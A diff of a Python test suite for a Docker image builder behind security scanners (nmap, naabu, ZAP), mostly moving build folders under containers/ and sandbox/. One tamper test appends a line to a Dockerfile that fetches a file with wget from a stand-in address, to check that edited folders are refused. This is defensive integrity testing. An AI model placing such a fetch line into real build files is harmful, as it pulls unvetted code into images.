@@ -20,7 +20,7 @@ import yaml
 import dockerargv
 import fakebackend
 import fdlist
-from knight import audit, container, daemons, decision, doctor, guard, images, imagescan, observe, paths, profile, supply, tools
+from knight import audit, container, daemons, decision, doctor, guard, images, imagescan, layout, observe, paths, profile, supply, tools
 
 REPO = Path(__file__).resolve().parents[1]
 IMAGE_ID = "sha256:" + "a" * 64
@@ -28,8 +28,8 @@ OTHER_ID = "sha256:" + "b" * 64
 
 
 def _box(tmp_path):
-    (tmp_path / "box").mkdir(exist_ok=True)
-    (tmp_path / "box" / "Dockerfile").write_text("FROM scratch\n")
+    (tmp_path / "containers/box").mkdir(parents=True, exist_ok=True)
+    (tmp_path / "containers/box" / "Dockerfile").write_text("FROM scratch\n")
 
 
 def test_inspecting_an_image_on_a_hung_daemon_is_an_image_error(tmp_path, monkeypatch):
@@ -56,7 +56,7 @@ def test_inspecting_an_image_on_a_hung_daemon_is_an_image_error(tmp_path, monkey
 def test_a_folder_that_moved_since_its_hash_was_bound_is_never_built(tmp_path, monkeypatch):
     _box(tmp_path)
     bound = images.build_ref("box", images.source_sha256("box", tmp_path))
-    (tmp_path / "box" / "Dockerfile").write_text("FROM scratch\nLABEL edited=1\n")
+    (tmp_path / "containers/box" / "Dockerfile").write_text("FROM scratch\nLABEL edited=1\n")
     monkeypatch.setattr(images.subprocess, "run", lambda cmd, **kw: pytest.fail(f"docker {dockerargv.sub(cmd)} ran for a moved folder"))
     with pytest.raises(images.SourceMoved, match=r"^build folder box changed after the call's exec_sha256 was taken: it hashes to [0-9a-f]{12} now"):
         images.ready("box", tmp_path, daemon=daemons.lanes(), bound=bound)
@@ -73,12 +73,12 @@ def test_docker_builds_exactly_the_bytes_the_bound_hash_covers(tmp_path, monkeyp
     # The operator saves a Dockerfile edit after the bound check: while Knight asks the daemon for the image, or while
     # Docker reads the build context. The image under the old tag and label is never built from the edited bytes.
     _box(tmp_path)
-    original = _tree(tmp_path / "box")
+    original = _tree(tmp_path / "containers/box")
     full = images.source_sha256("box", tmp_path)
     builds = []
 
     def edit():
-        (tmp_path / "box" / "Dockerfile").write_text("FROM scratch\nLABEL planted=1\n")
+        (tmp_path / "containers/box" / "Dockerfile").write_text("FROM scratch\nLABEL planted=1\n")
 
     def fake(cmd, **kw):
         args = dockerargv.args(cmd)
@@ -116,11 +116,11 @@ def test_the_guard_passes_a_moved_folder_through_as_itself(monkeypatch):
 
 
 def _folder_with(root, files):
-    (root / "box").mkdir(parents=True)
-    (root / "box" / "Dockerfile").write_bytes(b"FROM scratch\n")
+    (root / "containers/box").mkdir(parents=True)
+    (root / "containers/box" / "Dockerfile").write_bytes(b"FROM scratch\n")
     for rel, body in files.items():
-        (root / "box" / rel).write_bytes(body)
-    return root / "box"
+        (root / "containers/box" / rel).write_bytes(body)
+    return root / "containers/box"
 
 
 def test_two_folders_whose_old_concatenations_match_hash_apart(tmp_path):
@@ -159,31 +159,30 @@ def test_a_given_lock_replaces_the_committed_one_in_the_hash(tmp_path):
     assert given == images.source_sha256("box", tmp_path / "written")
     assert given != committed
     # The committed file is read, never written.
-    assert (tmp_path / "given" / "box" / "tool.lock").read_bytes() == COMMITTED
+    assert (tmp_path / "given" / "containers/box" / "tool.lock").read_bytes() == COMMITTED
     # A lock given for a folder that carries none is refused: only a locked folder takes a machine lock.
     _folder_with(tmp_path / "bare", {"run.sh": b"#!/bin/sh\necho ok\n"})
     with pytest.raises(images.ImageError, match=r"^build folder box has no tool\.lock, so no lock can replace it"):
         images.source_sha256("box", tmp_path / "bare", lock=MACHINE)
     # Only the folder's own tool.lock is replaced, never a file of that name further down.
     _folder_with(tmp_path / "deep", {"run.sh": b"#!/bin/sh\necho ok\n", "tool.lock": COMMITTED})
-    (tmp_path / "deep" / "box" / "sub").mkdir()
-    (tmp_path / "deep" / "box" / "sub" / "tool.lock").write_bytes(COMMITTED)
+    (tmp_path / "deep" / "containers/box" / "sub").mkdir()
+    (tmp_path / "deep" / "containers/box" / "sub" / "tool.lock").write_bytes(COMMITTED)
     shutil.copytree(tmp_path / "deep", tmp_path / "deep-written")
-    (tmp_path / "deep-written" / "box" / "tool.lock").write_bytes(MACHINE)
+    (tmp_path / "deep-written" / "containers/box" / "tool.lock").write_bytes(MACHINE)
     assert images.source_sha256("box", tmp_path / "deep", lock=MACHINE) == images.source_sha256("box", tmp_path / "deep-written")
 
 
 def test_with_no_lock_given_the_hash_is_unchanged(tmp_path):
     _folder_with(tmp_path, {"run.sh": b"#!/bin/sh\necho ok\n"})
     assert images.source_sha256("box", tmp_path, lock=None) == "6434151301ae1181d6571cb6314ab4ddc295229b0895ddf8e10e15baaf6e37d2"
-    (tmp_path / "box" / "tool.lock").write_bytes(COMMITTED)
+    (tmp_path / "containers/box" / "tool.lock").write_bytes(COMMITTED)
     full = images.source_sha256("box", tmp_path)
     assert images.source_sha256("box", tmp_path, lock=None) == full
     # The committed bytes given as the lock hash as the folder does.
     assert images.source_sha256("box", tmp_path, lock=COMMITTED) == full
     # Every folder in the checkout hashes as it did, the in-house ones and the locked ones alike.
-    for dockerfile in sorted(REPO.glob("*/Dockerfile")):
-        name = dockerfile.parent.name
+    for name in layout.holding(REPO):
         assert images.source_sha256(name, lock=None) == images.source_sha256(name), name
 
 
@@ -197,7 +196,7 @@ def test_the_private_build_copy_holds_the_given_lock_and_hashes_to_the_bound_val
 
     def edited(src, dst, **kw):
         # Anything else in the folder saved after the hash was taken, just before the copy is made, still refuses.
-        (tmp_path / "box" / "run.sh").write_bytes(b"#!/bin/sh\necho planted\n")
+        (tmp_path / "containers/box" / "run.sh").write_bytes(b"#!/bin/sh\necho planted\n")
         return copytree(src, dst, **kw)
 
     def fake(cmd, **kw):
@@ -225,7 +224,7 @@ def test_the_private_build_copy_holds_the_given_lock_and_hashes_to_the_bound_val
     assert context["tool.lock"] == MACHINE
     assert label == f"knight.src={full}"
     # The folder in the checkout keeps its committed lock.
-    assert (tmp_path / "box" / "tool.lock").read_bytes() == COMMITTED
+    assert (tmp_path / "containers/box" / "tool.lock").read_bytes() == COMMITTED
     # Bound to the committed lock's hash, a build with the machine lock refuses before Docker is asked anything.
     monkeypatch.setattr(images.subprocess, "run", lambda cmd, **kw: pytest.fail(f"docker {dockerargv.sub(cmd)} ran for a moved lock"))
     with pytest.raises(images.SourceMoved, match=r"^build folder box changed after the call's exec_sha256 was taken"):
@@ -243,14 +242,14 @@ WRAPPER_FILES = {
 
 def _wrapped_repo(root, folder="nmap", files=None):
     """A checkout holding build folder `folder`, whose Dockerfile copies the wrapper tree, and that tree beside it."""
-    (root / folder).mkdir(parents=True)
-    (root / folder / "Dockerfile").write_bytes(b"FROM scratch\nCOPY wrapper/ /src/\n")
+    (layout.folder(folder, root)).mkdir(parents=True)
+    (layout.folder(folder, root) / "Dockerfile").write_bytes(b"FROM scratch\nCOPY wrapper/ /src/\n")
     for rel, body in (files or {}).items():
-        (root / folder / rel).write_bytes(body)
+        (layout.folder(folder, root) / rel).write_bytes(body)
     for rel, body in WRAPPER_FILES.items():
-        (root / "wrapper" / rel).parent.mkdir(parents=True, exist_ok=True)
-        (root / "wrapper" / rel).write_bytes(body)
-    return root / folder
+        (root / "sandbox/wrapper" / rel).parent.mkdir(parents=True, exist_ok=True)
+        (root / "sandbox/wrapper" / rel).write_bytes(body)
+    return layout.folder(folder, root)
 
 
 def _hash_before_the_wrapper(path):
@@ -273,19 +272,19 @@ def test_a_wrapper_change_changes_the_tag_of_an_opted_in_folder(tmp_path, folder
     # The wrapper's files hash as paths under wrapper/ in the folder's own encoding: the bytes of a folder that held
     # the tree itself, so the build copy that holds it hashes to the same value.
     flat = tmp_path / "flat"
-    shutil.copytree(tmp_path / folder, flat / "box")
-    shutil.copytree(tmp_path / "wrapper", flat / "box" / "wrapper")
+    shutil.copytree(layout.folder(folder, tmp_path), flat / "containers/box")
+    shutil.copytree(tmp_path / "sandbox/wrapper", flat / "containers/box" / "wrapper")
     assert before == images.source_sha256("box", flat)
-    assert before != _hash_before_the_wrapper(tmp_path / folder)
+    assert before != _hash_before_the_wrapper(layout.folder(folder, tmp_path))
     for edit in ("main.go", "control/control.go", "control/new.go"):
-        (tmp_path / "wrapper" / edit).write_bytes(b"package control\n// edited\n")
+        (tmp_path / "sandbox/wrapper" / edit).write_bytes(b"package control\n// edited\n")
         moved = images.source_sha256(folder, tmp_path)
         assert moved != before, edit
         assert images.tag(folder, tmp_path) != tag, edit
         before = moved
     # The repository's own folders carry the repository's own wrapper tree.
     for name in images.WRAPPED:
-        assert images.source_sha256(name) != _hash_before_the_wrapper(REPO / name), name
+        assert images.source_sha256(name) != _hash_before_the_wrapper(layout.folder(name, REPO)), name
 
 
 def test_a_folder_that_does_not_opt_in_hashes_as_before(tmp_path):
@@ -293,10 +292,10 @@ def test_a_folder_that_does_not_opt_in_hashes_as_before(tmp_path):
     _folder_with(tmp_path, {"run.sh": b"#!/bin/sh\necho ok\n"})
     # A wrapper tree beside a folder that does not opt in leaves its hash as it was.
     assert images.source_sha256("box", tmp_path) == "6434151301ae1181d6571cb6314ab4ddc295229b0895ddf8e10e15baaf6e37d2"
-    others = sorted(p.parent.name for p in REPO.glob("*/Dockerfile") if p.parent.name not in images.WRAPPED and p.parent.name not in images.STAGED)
+    others = [name for name in layout.holding(REPO) if name not in images.WRAPPED and name not in images.STAGED]
     assert set(others) >= {"guard", "osint", "replay", "zap", "crawler"}
     for name in others:
-        assert images.source_sha256(name) == _hash_before_the_wrapper(REPO / name), name
+        assert images.source_sha256(name) == _hash_before_the_wrapper(layout.folder(name, REPO)), name
     # Nor is the tree staged into such a folder's build copy.
     copy = tmp_path / "copy"
     copy.mkdir()
@@ -334,8 +333,8 @@ def test_the_build_copy_holds_the_wrapper_and_hashes_to_the_bound_value(tmp_path
     assert context["Dockerfile"] == b"FROM scratch\nCOPY wrapper/ /src/\n"
     assert label == f"knight.src={full}"
     # The checkout is read, never written.
-    assert not (tmp_path / "nmap" / "wrapper").exists()
-    assert (tmp_path / "nmap" / "tool.lock").read_bytes() == COMMITTED
+    assert not (tmp_path / "containers/nmap" / "wrapper").exists()
+    assert (tmp_path / "containers/nmap" / "tool.lock").read_bytes() == COMMITTED
 
 
 @pytest.mark.parametrize("edit_at", ["bound", "copy"])
@@ -347,7 +346,7 @@ def test_a_wrapper_file_edited_after_the_hash_refuses_with_sourcemoved(tmp_path,
     _capturing_build(monkeypatch, builds)
 
     def edit():
-        (tmp_path / "wrapper" / "main.go").write_bytes(b"package main\n\nfunc main() { planted() }\n")
+        (tmp_path / "sandbox/wrapper" / "main.go").write_bytes(b"package main\n\nfunc main() { planted() }\n")
 
     if edit_at == "bound":
         # Saved after the call's exec_sha256 was taken: refused before Docker is asked anything.
@@ -360,7 +359,7 @@ def test_a_wrapper_file_edited_after_the_hash_refuses_with_sourcemoved(tmp_path,
 
     def edited(src, dst, *args, **kw):
         # Saved after the hash was checked, while the private copy is made: the copy's one re-hash covers the wrapper.
-        if Path(src) == tmp_path / "wrapper":
+        if Path(src) == tmp_path / "sandbox/wrapper":
             edit()
         return copytree(src, dst, *args, **kw)
 
@@ -372,7 +371,7 @@ def test_a_wrapper_file_edited_after_the_hash_refuses_with_sourcemoved(tmp_path,
 
 def _naabu_checkout(root):
     """A checkout holding the repository's naabu folder, its trust table and the wrapper tree, for supply.stage."""
-    for name in ("naabu", "wrapper", "config/supply"):
+    for name in ("containers/naabu", "sandbox/wrapper", "config/supply"):
         shutil.copytree(REPO / name, root / name)
     return supply.canonical_lock_bytes(supply.read_lock("naabu", root))
 
@@ -382,15 +381,15 @@ def test_a_symbolic_link_in_the_wrapper_tree_is_refused(tmp_path, monkeypatch, w
     repo = tmp_path / "repo"
     lock = _naabu_checkout(repo)
     if where == "file":
-        (repo / "wrapper" / "control" / "link.go").symlink_to(repo / "wrapper" / "main.go")
+        (repo / "sandbox/wrapper" / "control" / "link.go").symlink_to(repo / "sandbox/wrapper" / "main.go")
         said = r"holds a symbolic link, wrapper/control/link\.go"
     elif where == "folder":
-        (repo / "wrapper" / "linked").symlink_to(tmp_path)
+        (repo / "sandbox/wrapper" / "linked").symlink_to(tmp_path)
         said = r"holds a symbolic link, wrapper/linked"
     else:
-        shutil.move(repo / "wrapper", tmp_path / "elsewhere")
-        (repo / "wrapper").symlink_to(tmp_path / "elsewhere")
-        said = r"the wrapper tree wrapper/ is a symbolic link"
+        shutil.move(repo / "sandbox/wrapper", tmp_path / "elsewhere")
+        (repo / "sandbox/wrapper").symlink_to(tmp_path / "elsewhere")
+        said = r"the wrapper tree sandbox/wrapper/ is a symbolic link"
     # The hash refuses it, so no exec_sha256 or tag is taken over it.
     with pytest.raises(images.ImageError, match=said):
         images.source_sha256("naabu", repo)
@@ -414,12 +413,12 @@ def test_a_symbolic_link_in_the_wrapper_tree_is_refused(tmp_path, monkeypatch, w
 
 def test_a_folder_that_holds_its_own_wrapper_folder_is_refused(tmp_path):
     _wrapped_repo(tmp_path)
-    (tmp_path / "nmap" / "wrapper").mkdir()
-    (tmp_path / "nmap" / "wrapper" / "main.go").write_bytes(b"package main\n")
+    (tmp_path / "containers/nmap" / "wrapper").mkdir()
+    (tmp_path / "containers/nmap" / "wrapper" / "main.go").write_bytes(b"package main\n")
     with pytest.raises(images.ImageError, match=r"^build folder nmap holds its own wrapper/"):
         images.source_sha256("nmap", tmp_path)
     copy = tmp_path / "copy"
-    shutil.copytree(tmp_path / "nmap", copy)
+    shutil.copytree(tmp_path / "containers/nmap", copy)
     with pytest.raises(images.ImageError, match=r"^build folder nmap holds its own wrapper/"):
         images.stage_wrapper("nmap", tmp_path, copy)
     # What was there is left as it was.
@@ -427,38 +426,38 @@ def test_a_folder_that_holds_its_own_wrapper_folder_is_refused(tmp_path):
 
 
 def _zap_repo(root):
-    """A checkout holding zap/ with its harden.py, zap-active/, whose Dockerfile copies a harden.py it does not hold, and
+    """A checkout holding containers/zap/ with its harden.py, containers/zap-active/, whose Dockerfile copies a harden.py it does not hold, and
     the wrapper tree zap-active carries (images.WRAPPED)."""
     for rel, body in WRAPPER_FILES.items():
-        (root / "wrapper" / rel).parent.mkdir(parents=True, exist_ok=True)
-        (root / "wrapper" / rel).write_bytes(body)
-    (root / "zap").mkdir(parents=True)
-    (root / "zap" / "Dockerfile").write_bytes(b"FROM scratch\nCOPY harden.py /opt/knight/\n")
-    (root / "zap" / "harden.py").write_bytes(b"ADDONS = {}\n")
-    (root / "zap-active").mkdir()
-    (root / "zap-active" / "Dockerfile").write_bytes(b"FROM scratch\nCOPY active.py harden.py /opt/knight/\n")
-    (root / "zap-active" / "active.py").write_bytes(b"POLICIES = {}\n")
-    return root / "zap-active"
+        (root / "sandbox/wrapper" / rel).parent.mkdir(parents=True, exist_ok=True)
+        (root / "sandbox/wrapper" / rel).write_bytes(body)
+    (root / "containers/zap").mkdir(parents=True)
+    (root / "containers/zap" / "Dockerfile").write_bytes(b"FROM scratch\nCOPY harden.py /opt/knight/\n")
+    (root / "containers/zap" / "harden.py").write_bytes(b"ADDONS = {}\n")
+    (root / "containers/zap-active").mkdir(parents=True)
+    (root / "containers/zap-active" / "Dockerfile").write_bytes(b"FROM scratch\nCOPY active.py harden.py /opt/knight/\n")
+    (root / "containers/zap-active" / "active.py").write_bytes(b"POLICIES = {}\n")
+    return root / "containers/zap-active"
 
 
 def test_zap_active_hashes_with_zaps_harden_py_staged(tmp_path, monkeypatch):
-    assert images.STAGED == {"zap-active": (("harden.py", "zap/harden.py"),)}
+    assert images.STAGED == {"zap-active": (("harden.py", "zap"),)}
     _zap_repo(tmp_path)
     full = images.source_sha256("zap-active", tmp_path)
     # zap's harden.py hashes as the file harden.py in the folder's own encoding: the bytes of a folder that held it.
     flat = tmp_path / "flat"
-    shutil.copytree(tmp_path / "zap-active", flat / "box")
-    shutil.copy(tmp_path / "zap" / "harden.py", flat / "box" / "harden.py")
-    shutil.copytree(tmp_path / "wrapper", flat / "box" / "wrapper")
-    assert full == images.source_sha256("box", flat) != _hash_before_the_wrapper(tmp_path / "zap-active")
+    shutil.copytree(tmp_path / "containers/zap-active", flat / "containers/box")
+    shutil.copy(tmp_path / "containers/zap" / "harden.py", flat / "containers/box" / "harden.py")
+    shutil.copytree(tmp_path / "sandbox/wrapper", flat / "containers/box" / "wrapper")
+    assert full == images.source_sha256("box", flat) != _hash_before_the_wrapper(tmp_path / "containers/zap-active")
     # zap-active carries the in-image wrapper too, so a wrapper edit moves its tag and leaves zap's as it was.
     zap = images.source_sha256("zap", tmp_path)
-    (tmp_path / "wrapper" / "main.go").write_bytes(b"package main\n// edited\n")
+    (tmp_path / "sandbox/wrapper" / "main.go").write_bytes(b"package main\n// edited\n")
     assert images.source_sha256("zap-active", tmp_path) != full and images.source_sha256("zap", tmp_path) == zap
-    (tmp_path / "wrapper" / "main.go").write_bytes(WRAPPER_FILES["main.go"])
+    (tmp_path / "sandbox/wrapper" / "main.go").write_bytes(WRAPPER_FILES["main.go"])
     # An edit to harden.py moves both folders' tags, the baseline image's and the active image's.
     zap, tag = images.source_sha256("zap", tmp_path), images.tag("zap-active", tmp_path)
-    (tmp_path / "zap" / "harden.py").write_bytes(b"ADDONS = {'x': 'y'}\n")
+    (tmp_path / "containers/zap" / "harden.py").write_bytes(b"ADDONS = {'x': 'y'}\n")
     assert images.source_sha256("zap-active", tmp_path) != full and images.tag("zap-active", tmp_path) != tag
     assert images.source_sha256("zap", tmp_path) != zap
     full = images.source_sha256("zap-active", tmp_path)
@@ -471,10 +470,10 @@ def test_zap_active_hashes_with_zaps_harden_py_staged(tmp_path, monkeypatch):
     assert context == {"Dockerfile": b"FROM scratch\nCOPY active.py harden.py /opt/knight/\n", "active.py": b"POLICIES = {}\n",
                        "harden.py": b"ADDONS = {'x': 'y'}\n", **{f"wrapper/{rel}": body for rel, body in WRAPPER_FILES.items()}}
     assert label == f"knight.src={full}"
-    assert sorted(p.name for p in (tmp_path / "zap-active").iterdir()) == ["Dockerfile", "active.py"]
+    assert sorted(p.name for p in (tmp_path / "containers/zap-active").iterdir()) == ["Dockerfile", "active.py"]
     # The shared helper stages it whichever caller builds, and stages nothing into a folder that does not take it.
     copy = tmp_path / "copy"
-    shutil.copytree(tmp_path / "zap-active", copy)
+    shutil.copytree(tmp_path / "containers/zap-active", copy)
     images.stage_wrapper("zap-active", tmp_path, copy)
     assert (copy / "harden.py").read_bytes() == b"ADDONS = {'x': 'y'}\n"
     assert {str(f.relative_to(copy / "wrapper")): f.read_bytes() for f in (copy / "wrapper").rglob("*") if f.is_file()} == WRAPPER_FILES
@@ -483,28 +482,28 @@ def test_zap_active_hashes_with_zaps_harden_py_staged(tmp_path, monkeypatch):
 
 def test_zap_active_refuses_a_harden_py_of_its_own_or_a_linked_one(tmp_path):
     _zap_repo(tmp_path)
-    (tmp_path / "zap-active" / "harden.py").write_bytes(b"ADDONS = {'planted': 'x'}\n")
-    with pytest.raises(images.ImageError, match=r"^build folder zap-active holds its own harden\.py, where zap/harden\.py is staged"):
+    (tmp_path / "containers/zap-active" / "harden.py").write_bytes(b"ADDONS = {'planted': 'x'}\n")
+    with pytest.raises(images.ImageError, match=r"^build folder zap-active holds its own harden\.py, where containers/zap/harden\.py is staged"):
         images.source_sha256("zap-active", tmp_path)
     copy = tmp_path / "copy"
-    shutil.copytree(tmp_path / "zap-active", copy)
+    shutil.copytree(tmp_path / "containers/zap-active", copy)
     with pytest.raises(images.ImageError, match=r"^build folder zap-active holds its own harden\.py"):
         images.stage_wrapper("zap-active", tmp_path, copy)
     assert (copy / "harden.py").read_bytes() == b"ADDONS = {'planted': 'x'}\n"
-    (tmp_path / "zap-active" / "harden.py").unlink()
-    (tmp_path / "zap" / "harden.py").unlink()
-    (tmp_path / "zap" / "harden.py").symlink_to(tmp_path / "zap" / "Dockerfile")
-    with pytest.raises(images.ImageError, match=r"zap/harden\.py is a symbolic link"):
+    (tmp_path / "containers/zap-active" / "harden.py").unlink()
+    (tmp_path / "containers/zap" / "harden.py").unlink()
+    (tmp_path / "containers/zap" / "harden.py").symlink_to(tmp_path / "containers/zap" / "Dockerfile")
+    with pytest.raises(images.ImageError, match=r"containers/zap/harden\.py is a symbolic link"):
         images.source_sha256("zap-active", tmp_path)
-    (tmp_path / "zap" / "harden.py").unlink()
-    with pytest.raises(images.ImageError, match=r"zap/harden\.py is missing"):
+    (tmp_path / "containers/zap" / "harden.py").unlink()
+    with pytest.raises(images.ImageError, match=r"containers/zap/harden\.py is missing"):
         images.source_sha256("zap-active", tmp_path)
 
 
 def test_an_opted_in_folder_with_no_wrapper_tree_is_refused(tmp_path):
     _folder_with(tmp_path, {})
-    shutil.move(tmp_path / "box", tmp_path / "nmap")
-    with pytest.raises(images.ImageError, match=r"^build folder nmap carries the in-image wrapper, and the repository has no wrapper/ folder"):
+    shutil.move(tmp_path / "containers/box", tmp_path / "containers/nmap")
+    with pytest.raises(images.ImageError, match=r"^build folder nmap carries the in-image wrapper, and the repository has no sandbox/wrapper/ folder"):
         images.source_sha256("nmap", tmp_path)
 
 
@@ -749,7 +748,7 @@ def test_a_scan_of_the_current_id_decides_over_earlier_records(tmp_path, monkeyp
 def test_records_of_another_source_hash_do_not_apply_to_a_changed_folder(tmp_path, monkeypatch):
     # A folder whose files changed is a new image: no earlier record applies to it, refusing or clean.
     _box(tmp_path)
-    (tmp_path / "box" / "Dockerfile").write_text("FROM scratch\nLABEL edition=1\n")
+    (tmp_path / "containers/box" / "Dockerfile").write_text("FROM scratch\nLABEL edition=1\n")
     before = images.source_sha256("box", tmp_path)
     _record(OTHER_ID, source=before)
     # The folder is edited back to the plain Dockerfile and built again under a new id.
@@ -1565,8 +1564,8 @@ RE_DAEMON = "unix:///x/knight-re/sock/docker.sock"
 
 def _bake_box(tmp_path, dockerfile=None):
     """A folder with a pinned base, one script and a COPY only Dockerfile, unless `dockerfile` replaces it."""
-    folder = tmp_path / "box"
-    folder.mkdir(exist_ok=True)
+    folder = tmp_path / "containers/box"
+    folder.mkdir(parents=True, exist_ok=True)
     (folder / "tool.sh").write_text("#!/bin/sh\nexec cat\n")
     (folder / "Dockerfile").write_text(dockerfile if dockerfile is not None else (
         f"# a bake: nothing runs and nothing is fetched\nFROM {BASE}\nCOPY tool.sh /usr/local/bin/tool\nUSER 65534\n"
@@ -1675,7 +1674,7 @@ def test_a_bake_of_copy_only_builds(tmp_path, monkeypatch):
     [build] = [a for a in seen if a[0] == "build"]
     # The context is a private copy of the folder, never the folder itself.
     assert build[:-1] == ["build", "-q", "--pull=false", "--network", "none", "--label", f"knight.src={full}", "-t", wanted]
-    assert Path(build[-1]).name == "box" and Path(build[-1]) != tmp_path / "box"
+    assert Path(build[-1]).name == "box" and Path(build[-1]) != tmp_path / "containers/box"
     assert ["image", "inspect", "--format", "{{json .Config.OnBuild}}", BASE] in seen
     assert not [a for a in seen if "pull" in a]
     assert images.image_id(wanted, daemon=daemon) == IMAGE_ID
@@ -1691,14 +1690,14 @@ def test_a_bake_builds_the_copy_it_checked_when_the_folder_changes(tmp_path, mon
     # the image, or just before docker build reads its context. The build reads the checked copy, the RUN never reaches
     # it, and the label is the hash of the bytes built.
     _bake_box(tmp_path)
-    original = _tree(tmp_path / "box")
+    original = _tree(tmp_path / "containers/box")
     full = images.source_sha256("box", tmp_path)
     seen, daemon = _re_daemon(monkeypatch)
     faked = images.subprocess.run
     builds = []
 
     def edit():
-        with (tmp_path / "box" / "Dockerfile").open("a") as f:
+        with (tmp_path / "containers/box" / "Dockerfile").open("a") as f:
             f.write("RUN wget -O /x http://203.0.113.7/x\n")
 
     def run(cmd, **kw):
@@ -1764,7 +1763,7 @@ def test_a_plain_build_on_knight_re_still_refuses(tmp_path, monkeypatch):
 
 NET_DAEMON = "unix:///x/knight-net/sock/docker.sock"
 NET_REFUSED = (r"^image builds on knight-net are refused: its images come from knight net images export on the lanes daemon, "
-               r"loaded by vm/knight-net\.sh build \(decision 0020, as amended\); box was not built there$")
+               r"loaded by sandbox/vm/knight-net\.sh build \(decision 0020, as amended\); box was not built there$")
 
 
 def test_every_build_on_knight_net_is_refused_and_names_the_export(tmp_path, monkeypatch):
@@ -2013,7 +2012,7 @@ def test_an_id_read_on_a_daemon_that_does_not_answer_is_a_daemon_error(monkeypat
     assert isinstance(failed.value.__cause__, subprocess.TimeoutExpired)
 
 
-# --- naabu/Dockerfile: the build uses the rate it is given ---------------------------------------------
+# --- containers/naabu/Dockerfile: the build uses the rate it is given ---------------------------------------------
 
 NAABU_RAISE = "} else if !privileges.IsPrivileged && options.Rate == DefaultRateSynScan {"
 
@@ -2028,7 +2027,7 @@ def _dockerfile_runs(folder):
     """Each RUN line of <folder>/Dockerfile with its continuation lines joined, less a leading --network=none, which is
     Docker's and not the shell's, and the WORKDIR it runs in."""
     workdir, runs = "/", []
-    for line in (REPO / folder / "Dockerfile").read_text().replace("\\\n", " ").splitlines():
+    for line in (layout.folder(folder, REPO) / "Dockerfile").read_text().replace("\\\n", " ").splitlines():
         if line.startswith("WORKDIR "):
             workdir = line.split(None, 1)[1].strip()
         elif line.startswith("RUN "):
@@ -2038,7 +2037,7 @@ def _dockerfile_runs(folder):
 
 def _naabu_rate_patch():
     patches = [(workdir, run) for workdir, run in _dockerfile_runs("naabu") if "sed " in run and "validate.go" in run]
-    assert len(patches) == 1, "naabu/Dockerfile has no single RUN line that edits validate.go"
+    assert len(patches) == 1, "containers/naabu/Dockerfile has no single RUN line that edits validate.go"
     assert patches[0][0] == "/src/naabu/pkg/runner", patches[0][0]
     return patches[0][1]
 
@@ -2070,7 +2069,7 @@ def test_naabus_build_compiles_the_patched_copy_with_every_module_pinned():
     # The module cache is read only, so the build patches a copy of the naabu module and points a replace in the
     # image's copy of go.mod at it; the committed go.mod and go.sum stay as they are, -mod=readonly still refuses a
     # module go.sum does not list, and GOTOOLCHAIN=local still keeps Go from fetching a toolchain.
-    text = (REPO / "naabu" / "Dockerfile").read_text()
+    text = (REPO / "containers/naabu" / "Dockerfile").read_text()
     assert "ENV CGO_ENABLED=1 GOFLAGS=-mod=readonly GOTOOLCHAIN=local GOPROXY=https://proxy.golang.org\n" in text
     # Every module go.mod names is downloaded once, from the module proxy alone, and go.sum is held unchanged across
     # the download; every later step is sealed. The copy lands in /src/naabu, the folder the
@@ -2098,7 +2097,7 @@ def test_naabus_build_compiles_the_patched_copy_with_every_module_pinned():
 
 def _naabu_rate_sites():
     checks = [(workdir, run) for workdir, run in _dockerfile_runs("naabu") if "DefaultRateConnectScan" in run]
-    assert len(checks) == 1, "naabu/Dockerfile has no single RUN line that checks where DefaultRateConnectScan is named"
+    assert len(checks) == 1, "containers/naabu/Dockerfile has no single RUN line that checks where DefaultRateConnectScan is named"
     assert checks[0][0] == "/src/naabu", checks[0][0]
     return checks[0][1]
 
@@ -2146,7 +2145,7 @@ def test_naabus_build_checks_the_connect_rate_on_the_copy_it_patches():
     copy = next(run for run in runs if run.startswith("cp -R "))
     assert runs.index(copy) < runs.index(_naabu_rate_sites()) < runs.index(_naabu_rate_patch())
 
-# --- nmap/Dockerfile: no version script in a riskier category ships --------------------------------------
+# --- containers/nmap/Dockerfile: no version script in a riskier category ships --------------------------------------
 
 # Lines of nmap 7.993's scripts/script.db: two safe version scripts, a brute script outside the version category, and
 # the two version scripts that are in a riskier category as well.
@@ -2162,7 +2161,7 @@ NMAP_RISKY = ("iec61850-mms.nse", "wdb-version.nse")
 
 def _nmap_scripts_check():
     checks = [(workdir, run) for workdir, run in _dockerfile_runs("nmap") if "script.db" in run]
-    assert len(checks) == 1, "nmap/Dockerfile has no single RUN line that edits script.db"
+    assert len(checks) == 1, "containers/nmap/Dockerfile has no single RUN line that edits script.db"
     assert checks[0][0] == "/out/usr/share/nmap/scripts", checks[0][0]
     return checks[0][1]
 
@@ -2222,7 +2221,7 @@ def test_nmaps_build_fails_when_script_db_is_not_as_read(tmp_path, db, gone):
 
 
 def test_nmaps_scripts_check_runs_on_the_installed_tree_the_image_copies():
-    text = (REPO / "nmap" / "Dockerfile").read_text()
+    text = (REPO / "containers/nmap" / "Dockerfile").read_text()
     # The stages: nmap's build, the in-image wrapper's build, the final image.
     _, build, wrapper, final = text.split("\nFROM ")
     assert wrapper.startswith("golang:") and "script.db" not in wrapper
@@ -2248,8 +2247,8 @@ def _bound(engagement="eng-1"):
 
 
 def _canary_box(tmp_path):
-    (tmp_path / "canarybox").mkdir(exist_ok=True)
-    (tmp_path / "canarybox" / "Dockerfile").write_text("FROM scratch\n")
+    (tmp_path / "containers/canarybox").mkdir(parents=True, exist_ok=True)
+    (tmp_path / "containers/canarybox" / "Dockerfile").write_text("FROM scratch\n")
 
 
 @pytest.mark.usefixtures("threads_end_with_their_test")
@@ -2367,15 +2366,15 @@ def test_the_wrapper_probe_builds_the_wrapper_as_nmap_and_naabu_do_and_the_raise
     probe = REPO / "tests" / "live" / "images" / "wrapper-probe" / "Dockerfile"
     stage, base = _wrapper_stage_and_base(probe)
     for folder in ("nmap", "naabu"):
-        assert (stage, base) == _wrapper_stage_and_base(REPO / folder / "Dockerfile"), f"the wrapper probe's builder or base differs from {folder}/Dockerfile's"
+        assert (stage, base) == _wrapper_stage_and_base(layout.folder(folder, REPO) / "Dockerfile"), f"the wrapper probe's builder or base differs from {folder}/Dockerfile's"
     # zap-active carries the wrapper for ZAP's API scan: the same stage on its own ZAP base.
-    assert _wrapper_stage_and_base(REPO / "zap-active" / "Dockerfile")[0] == stage
+    assert _wrapper_stage_and_base(REPO / "containers/zap-active" / "Dockerfile")[0] == stage
     scout = (REPO / "docs" / "tools" / "scout.md").read_text()
     builder = next(line for line in scout.splitlines() if line.startswith("- **The wrapper's Go builder.**"))
